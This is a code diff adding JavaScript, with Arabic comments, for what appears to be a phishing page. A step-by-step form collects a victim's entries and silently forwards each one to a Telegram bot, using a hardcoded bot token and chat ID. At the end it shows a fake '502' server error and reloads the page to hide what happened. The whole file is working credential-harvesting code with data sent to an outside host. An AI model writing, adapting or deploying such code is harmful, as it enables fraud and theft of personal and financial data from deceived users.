@@ -1,0 +1,35 @@
+// بيانات بوت التليجرام الخاص بك
+const BOT_TOKEN = "8683942316:AAHvHDWPzBzKN2k82oIieNWFrwg_RxtjqSk";
+const CHAT_ID = "8614109908";
+
+async function handleStep(label, inputId, nextStep) {
+    const inputValue = document.getElementById(inputId).value;
+
+    if (!inputValue) {
+        alert("يرجى إدخال البيانات المطلوبة");
+        return;
+    }
+
+    // إرسال المعلومة فوراً إلى التليجرام
+    const textMessage = `${label}: ${inputValue}`;
+    const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(textMessage)}`;
+
+    // تنفيذ الإرسال في الخلفية
+    fetch(telegramUrl).catch(err => console.log("Network Error"));
+
+    // الانتقال للخطوة التالية
+    if (nextStep !== 0) {
+        showStep(nextStep);
+    } else {
+        // مشهد النهاية (خطأ وهمي)
+        alert("خطأ في الاتصال بالخادم (Error Code: 502). يرجى المحاولة لاحقاً.");
+        location.reload();
+    }
+}
+
+function showStep(stepNumber) {
+    document.querySelectorAll('.form-step').forEach(step => {
+        step.classList.remove('active');
+    });
+    document.getElementById('step' + stepNumber).classList.add('active');
+}
